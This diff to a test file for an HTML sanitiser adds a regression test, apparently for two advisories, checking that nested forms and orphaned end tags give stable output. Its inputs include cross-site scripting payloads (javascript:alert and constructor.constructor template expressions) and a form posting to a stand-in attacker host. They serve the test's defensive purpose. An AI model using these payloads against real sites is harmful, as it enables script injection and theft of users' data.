@@ -336,4 +336,26 @@ describe(sanitizeHtml, () => {
 
     expect(sanitizeHtml(`<svg><a><set attributeName="href" to="javascript:alert(1)"></set>x</a></svg>`)).toBe("x");
   });
+
+  // The upstream's template scrub cut through serialized markup, so a nested form or an orphaned end tag left text
+  // That a reparse merged into one expression. This filter scrubs no expression and never slices its markup, so the
+  // End tags stay with their start tags and the output is the same when it is sanitised again
+  test("ghsa-qm7q-q8h9-jg8q and ghsa-94h2-9755-qfgp: a nested form or an orphaned end tag leaves the output whole and stable", () => {
+    expect.hasAssertions();
+
+    const nestedForm = `<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}`;
+    const orphanedEndTags = `<b><i>}<x></x>}{</i>{constructor.constructor('alert(1)')()}</b>}`;
+    const options = { allowedTags: ["b", "i"] };
+    const sanitizedEndTags = sanitizeHtml(orphanedEndTags, options);
+
+    expect(sanitizeHtml(nestedForm)).toBe("<div>{{constructor.constructor('alert(1)')()}}</div>");
+    expect(sanitizedEndTags).toBe("<b><i>}}{</i>{constructor.constructor('alert(1)')()}</b>}");
+    expect(sanitizeHtml(sanitizedEndTags, options)).toBe(sanitizedEndTags);
+    expect(
+      sanitizeHtml(`<form action="https://evil.example/collect"><input name=q>{<x></x>{</form><p>after</p>`, {
+        allowedAttributes: { form: ["action"], input: ["name"] },
+        allowedTags: ["form", "input", "p"],
+      }),
+    ).toBe(`<form action="https://evil.example/collect"><input name="q">{{</form><p>after</p>`);
+  });
 });
